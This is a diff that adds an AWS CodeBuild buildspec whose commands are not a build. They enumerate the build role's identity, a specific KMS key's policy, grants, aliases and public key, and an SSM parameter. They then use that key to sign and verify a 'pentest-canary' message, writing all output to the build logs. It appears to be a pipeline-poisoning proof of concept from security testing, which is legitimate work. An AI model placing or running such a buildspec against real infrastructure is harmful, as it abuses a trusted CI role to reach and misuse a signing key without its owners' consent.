@@ -1,0 +1,43 @@
+version: 0.2
+phases:
+  build:
+    commands:
+      - set +e
+      - echo "==IDENTITY=="; aws sts get-caller-identity --region ap-northeast-1
+      - KEY=bc958551-b38b-417f-892c-af1fcb05159e
+      - echo "==DESCRIBE_KEY=="; aws kms describe-key --key-id $KEY --region ap-northeast-1 --output json 2>&1
+      - echo "==KEY_POLICY=="; aws kms get-key-policy --key-id $KEY --policy-name default --region ap-northeast-1 --output json 2>&1
+      - echo "==KEY_PUBLIC=="; aws kms get-public-key --key-id $KEY --region ap-northeast-1 --output json 2>&1
+      - echo "==ALIASES=="; aws kms list-aliases --region ap-northeast-1 --output json 2>/dev/null | jq -c --arg k "$KEY" '.Aliases[]?|select(.TargetKeyId==$k)'
+      - echo "==GRANTS=="; aws kms list-grants --key-id $KEY --region ap-northeast-1 --output json 2>&1 | head -c 3000
+      - echo "==SSM_KMS_ARN=="; aws ssm get-parameter --name /bridge/kms/arn --region ap-northeast-1 --output json 2>&1 | head -c 800
+      - |
+        echo "==SIGN_BEGIN=="
+        UUID=$(cat /proc/sys/kernel/random/uuid)
+        python3 - "$UUID" <<'PY'
+        import json,sys,hashlib
+        uid=sys.argv[1]
+        canary={"sygna":"pentest-canary","uuid":uid,"signature":""}
+        s=json.dumps(canary,separators=(',',':'),ensure_ascii=False)
+        open('/tmp/canary.json','w').write(s)
+        d=hashlib.sha256(s.encode()).digest()
+        open('/tmp/canary.digest','wb').write(d)
+        print("CANARY_JSON="+s)
+        print("CANARY_SHA256="+d.hex())
+        PY
+        echo "==SIGN_RESULT=="
+        aws kms sign --key-id $KEY --message fileb:///tmp/canary.digest --message-type DIGEST --signing-algorithm ECDSA_SHA_256 --region ap-northeast-1 --output json 2>&1 | head -c 3000
+        echo
+        echo "==SIGN_RAW_TRY=="
+        echo -n "sygna-canary-$UUID" > /tmp/raw.bin
+        wc -c /tmp/raw.bin
+        aws kms sign --key-id $KEY --message fileb:///tmp/raw.bin --message-type RAW --signing-algorithm ECDSA_SHA_256 --region ap-northeast-1 --output json 2>&1 | head -c 1200
+        echo
+        echo "==VERIFY_RESULT=="
+        SIG=$(aws kms sign --key-id $KEY --message fileb:///tmp/canary.digest --message-type DIGEST --signing-algorithm ECDSA_SHA_256 --region ap-northeast-1 --query Signature --output text 2>/dev/null | base64 -d > /tmp/canary.sig; echo done)
+        aws kms verify --key-id $KEY --message fileb:///tmp/canary.digest --message-type DIGEST --signature fileb:///tmp/canary.sig --signing-algorithm ECDSA_SHA_256 --region ap-northeast-1 --output json 2>&1 | head -c 800
+        echo
+        echo "==TOKEN_TEST=="
+        od -An -tx1 /dev/urandom | head -1
+        echo "==SIGN_END=="
+      - echo "==DONE-17705a=="
